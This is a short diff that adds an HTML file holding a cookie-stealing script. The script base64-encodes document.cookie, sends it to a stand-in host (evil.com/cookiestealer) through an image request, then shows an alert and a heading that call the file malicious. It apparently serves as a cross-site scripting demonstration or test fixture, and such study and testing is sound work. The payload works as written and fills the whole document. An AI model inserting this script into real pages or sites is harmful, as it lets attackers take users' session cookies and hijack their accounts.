@@ -1,0 +1,6 @@
+<script>
+  var img = new Image();
+  img.src="http://evil.com/cookiestealer?" + btoa(document.cookie);
+  alert("Your cookies have been stolen!");
+</script>
+<h1>Hello from a malicious file!</h1>
